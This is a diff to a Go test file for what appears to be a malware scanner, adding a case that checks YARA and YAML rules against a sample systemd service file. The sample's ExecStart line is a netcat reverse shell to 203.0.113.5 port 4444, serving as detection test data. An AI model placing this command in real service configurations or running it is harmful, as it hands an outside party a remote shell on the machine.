@@ -2316,6 +2316,15 @@ func TestRenamedYARARuleClaims(t *testing.T) {
 			wantYARAHit: true,
 		},
 		{
+			name:        "systemd service rename",
+			yamlRule:    "backdoor_systemd_service",
+			yaraRule:    "backdoor_systemd_service_malicious",
+			ext:         ".service",
+			sample:      "[Service]\nExecStart=/bin/nc -e /bin/sh 203.0.113.5 4444\n",
+			wantYAMLHit: true,
+			wantYARAHit: true,
+		},
+		{
 			name:        "CryptoLoot rename",
 			yamlRule:    "miner_cryptoloot_js",
 			yaraRule:    "miner_cryptoloot",
